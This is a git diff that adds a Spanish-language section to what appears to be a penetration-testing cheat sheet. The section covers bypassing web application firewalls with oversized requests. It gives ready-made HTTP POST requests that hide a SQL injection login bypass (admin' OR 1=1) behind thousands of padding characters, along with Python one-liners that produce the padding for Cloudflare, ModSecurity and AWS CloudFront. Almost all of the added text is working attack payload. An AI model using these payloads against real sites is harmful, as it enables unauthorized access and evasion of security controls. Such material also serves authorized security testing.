@@ -75,3 +75,47 @@ GET /admin. HTTP/1.1
 ```
 ## Link Util.
 https://github.com/grrrdog/weird_proxies
+
+# 🦕 Waf Bypass Oversized Requests.
+> Agregar miles de caracteres antes del payload.
+
+**`⃤⃞⃟⃤`** Cloudflare.
+```bash
+POST / HTTP/1.1
+Host: example.com
+Content-Length: 8249
+
+foo=8172_Caracteres&username=admin'+OR+1=1--+-&password=admin
+```
+```bash
+python3 -c 'print("A" * 8172)' | wl-copy
+```
+**`⃤⃞⃟⃤`** ModSecurity.
+```bash
+POST / HTTP/1.1
+Host: example.com
+Content-Length: 8249
+
+foo=131072_Caracteres&username=admin'+OR+1=1--+-&password=admin
+```
+```bash
+1. python3 -c 'print("A" * 131072)' | wl-copy
+2. python3 -c 'print("A" * 1048576)' | wl-copy
+```
+**`⃤⃞⃟⃤`** Aws / Cloudfront.
+```bash
+POST / HTTP/1.1
+Host: example.com
+Content-Length: 8249
+
+foo=8192_Caracteres&username=admin'+OR+1=1--+-&password=admin
+```
+```bash
+1. python3 -c 'print("A" * 8192)' | wl-copy
+2. python3 -c 'print("A" * 16384)' | wl-copy
+```
+https://www.blackhillsinfosec.com/bypassing-wafs-using-oversized-requests/
+
+
+
+
